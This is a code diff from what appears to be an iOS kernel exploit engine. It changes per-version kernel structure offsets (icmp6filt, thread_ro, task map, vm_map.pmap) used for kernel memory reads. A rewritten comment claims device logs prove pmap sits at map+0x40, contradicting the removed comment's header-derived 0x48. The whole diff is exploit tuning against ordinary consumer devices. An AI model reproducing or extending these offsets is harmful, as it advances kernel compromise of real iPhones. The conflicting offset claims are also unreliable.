@@ -123,22 +123,22 @@ const ds_branch *ds_offsets_select_branch(void) {
         ds_fill_branch(slot, "26.x", true,
                        modern_icmp6filt, 0x23c, 0x298,
                        0x390, 0x18,      // t_ro 0x390 — TODO upstream: device-dependent
-                       0x28, 0x48);
+                       0x28, 0x40);
     } else if (major >= 18) {
         ds_fill_branch(slot, "18.x", true,
                        modern_icmp6filt, 0x254, 0x2b0,
                        0x378, 0x18,      // t_ro changes with 18.1/18.4/18.6 — candidates
-                       0x28, 0x48);
+                       0x28, 0x40);
     } else if (major > 17 || (major == 17 && minor >= 4)) {
         ds_fill_branch(slot, "17.4+", true,
                        modern_icmp6filt, 0x254, 0x2b0,
                        0x3a0, 0x18,
-                       0x28, 0x48);
+                       0x28, 0x40);
     } else if (major == 17) {
         ds_fill_branch(slot, "17.1-17.3", true,
                        modern_icmp6filt, 0x24c, 0x2a8,
                        0x368, 0x18,
-                       0x28, 0x48);
+                       0x28, 0x40);
     } else if (major >= 15) {
         // "<17.1" legacy branch. Upstream marked the t_ro value device-dependent;
         // this fork measured 0x350 with thread_ro_proc 0x10 on iOS 16.7.16 / A11
@@ -147,7 +147,7 @@ const ds_branch *ds_offsets_select_branch(void) {
         ds_fill_branch(slot, "legacy<17.1", true,
                        legacy_icmp6filt, 0x22c, 0x288,
                        0x350, 0x10,
-                       0x28, 0x48);
+                       0x28, 0x40);
     }
     return slot;
 }
@@ -173,18 +173,22 @@ const size_t    ds_t_ro_candidates_26_count    = 3;
 // via the pmap backref below before any use).
 const uint64_t ds_task_map_candidates[] = { 0x28, 0x20, 0x30 };
 const size_t    ds_task_map_count = 3;
-// vm_map.pmap — derived from the ACTUAL xnu-8792.81.2 headers (iOS 16.7.x, the branch
-// this engine runs on), fixing the round-43 arithmetic error:
-//   struct _vm_map = lck_rw_t lock @0x00 (16 B — lock_rw.h:67 literally says
-//   "arm64: 16") + vm_map_header @0x10 { links 32 (vm_map.h:530, "first, last, min,
-//   max" = 4x8) + nentries 4 + page_shift 2 + pad 2 + bitfield 4 (unsigned int unit,
-//   vm_map.h:535-537 — round 43 wrongly counted 2) + rb_head 8 (vm_map_store.h:56,
-//   RB_HEAD = one pointer) } = 0x38 ⇒ pmap @ 0x48 (vm_map.h:571).
-// VM_MAP_STORE_USE_RB is enabled by default (vm_map_store.h:37-40).
-// Round 43's 0x40 lands EXACTLY on rb_head_store.rbh_root — a plausible-looking heap
-// pointer that passes plausibility and then fails the (tte, ttep) invariant, which is
-// precisely the device log ("no map.pmap candidate produced a consistent root pair",
-// 4/4 runs). 0x40/0x38 are kept as fallbacks for layout drift; every candidate is
-// still geometrically verified, so a wrong one only costs safe reads.
-const uint64_t ds_map_pmap_candidates[] = { 0x48, 0x40, 0x38 };
+// vm_map.pmap — DEVICE-PROVEN (round 53, DarkSwordLog.txt 16.7.16/A11, stable over
+// three runs):
+//   map+0x10/+0x18 = hdr.links.prev/next  (kernel-heap vm_map_entry pointers)
+//   map+0x20/+0x28 = hdr.links.start/end  (0x104088000 / 0x2d8000000 — iOS 16 16K
+//                    user maps carry a RAISED min_offset; vm_map.h:207-212)
+//   map+0x30       = hdr.nentries         (0x197/0x199 = 407/409, churns with mappings)
+//   map+0x38       = hdr.rb_head.rbh_root (kernel-heap pointer in the entry zone,
+//                    changes between runs — vm_map_store.h RB_HEAD)
+//   ⇒ the header is 0x30 bytes (links 32 + nentries 4 + page_shift 2 + pad 2 +
+//     rb_head 8), so struct _vm_map.pmap sits at map+0x40: a STABLE kernel pointer
+//     0xffffffe0d4612548 holding a live (tte, ttep) root pair — pmap.h:326-331 puts
+//     tte@0x00/ttep@0x08 and pmap.c:2918 sets ttep = ml_static_vtop(tte). The pair's
+//     bias 0xFFFFFFE832000000 is the phystokv constant, and the root tails 0x...F9C0
+//     are a subPageL1 64-byte slot (offset 0x39C0 = 232 × 64).
+//   The round-50 "0x48" guess actually reads a churning user-VA hint, not the pmap.
+//   0x48/0x38 stay as fallbacks; every candidate is still geometrically verified,
+//   so a wrong one only costs safe reads.
+const uint64_t ds_map_pmap_candidates[] = { 0x40, 0x48, 0x38 };
 const size_t    ds_map_pmap_count = 3;
